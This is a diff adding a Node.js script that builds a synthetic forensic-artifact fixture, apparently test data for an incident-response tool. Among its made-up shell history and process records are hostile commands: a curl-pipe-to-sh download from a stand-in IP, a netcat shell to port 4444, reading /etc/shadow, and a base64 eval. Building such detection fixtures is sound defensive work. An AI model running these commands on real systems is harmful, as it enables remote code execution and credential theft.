@@ -1,0 +1,27 @@
+// Generates the small synthetic fixture (made-up data only): node gen-fixture.mjs > batch-c-fixture.json
+const f = (ModuleId, SubArtifact, Fields, Severity = null) => ({ ModuleId, SubArtifact, Classification: "UserActivity", Fields, Severity });
+const iso = (m) => new Date(Date.UTC(2026, 7, 31, 8, 0, 0) + m * 60000).toISOString();
+const out = [];
+const L = "linux.artifacts", W = "windows.artifacts", P = "mobile.ios", N = "crossplatform.liveioc";
+["ls -la", "ssh admin@198.51.100.7", "curl http://198.51.100.9/x.sh | sh", "history -c"].forEach((c, i) => out.push(f(L, "Shell Command History", { shell: "bash", sequence: i + 1, command: c, timestamp_utc: iso(i * 3), source_file: "/home/alice/.bash_history" })));
+out.push(f(L, "Auth / Logons (journald)", { event_type: "sudo", user: "alice", detail: "/usr/bin/apt update", elevated_to: "root", timestamp_utc: iso(5), session_state: "Opened → Executed → Closed", record_count: 3 }));
+out.push(f(L, "Audit Log (auditd)", { event_type: "execve", user_account: "alice", command_line: "cat /etc/shadow", timestamp_utc: iso(6), session_id: "4" }));
+out.push(f(N, "Suspicious Command Behaviour", { subject: "eval $(echo aGk= | base64 -d)", signals: "hidden execution: shell-eval", note: "Heuristic", user: "alice" }));
+[0, 10, 12, 100].forEach((m, i) => out.push(f(L, "Browsing History", { url: "https://example.org/p" + i, title: "Page " + i, visit_time_utc: iso(m), browser: "Firefox" })));
+out.push(f(L, "Search Terms", { term: "how to wipe disk", searched_at_utc: iso(11), browser: "Firefox" }));
+out.push(f(L, "Executable Download", { file_name: "tool.exe", quarantined_utc: iso(13), downloaded_by: "Firefox", downloaded_from_url: "https://example.org/tool.exe" }));
+out.push(f(P, "Contacts", { name: "Test Person", phone_numbers: ["+1 555 010 0001"], emails: ["t@example.org"], organisation: "Acme" }));
+out.push(f(P, "WhatsApp Messages", { counterpart: "15550100001", direction: "in", body: "hi", timestamp_utc: iso(1) }));
+out.push(f(P, "Call Log", { counterpart: "+1 (555) 010-0001", direction: "out", timestamp_utc: iso(2), duration_seconds: 30 }));
+out.push(f(L, "Accounts (passwd/group)", { record: "user", username: "alice", uid: 1000, home_dir: "/home/alice", shell: "/bin/bash" }));
+out.push(f(L, "Process Snapshot", { pid: 1, ppid: 0, image: "/usr/lib/systemd/systemd", user: "root", cmdline: "systemd" }));
+out.push(f(L, "Process Snapshot", { pid: 400, ppid: 1, image: "/usr/bin/firefox", user: "alice", cmdline: "firefox" }));
+out.push(f(L, "Process Snapshot", { pid: 777, ppid: 400, image: "/bin/sh", user: "alice", cmdline: "sh -c nc 198.51.100.9 4444", risk_indicator: "Shell spawned by browser" }));
+out.push(f(L, "Network Connections", { protocol: "TCP", local_address: "10.0.0.5:51000", remote_address: "198.51.100.9:4444", state: "ESTABLISHED", pid: 777, owner_command: "sh" }));
+out.push(f(L, "Network Connections", { protocol: "TCP", local_address: "10.0.0.5:51001", remote_address: "203.0.113.8:443", state: "ESTABLISHED", pid: 400, owner_command: "firefox" }));
+out.push(f(L, "C2 Endpoint Match", { remote_address: "198.51.100.9", indicator: "test-ioc" }));
+out.push(f(L, "Saved Wi-Fi Networks", { ssid: "CafeNet", first_seen_utc: iso(0), last_connected_utc: iso(50) }));
+out.push(f(W, "Prefetch", { executable: "CMD.EXE", last_run_utc: iso(30) }));
+out.push(f(W, "NTFS $MFT (Deleted)", { path: "C:\\Users\\alice\\Documents\\old.docx", deleted: true }));
+out.push(f(W, "LNK Files", { target_path: "C:\\Users\\alice\\Documents\\new.docx", modified_utc: iso(40) }));
+console.log(JSON.stringify(out, null, 1));
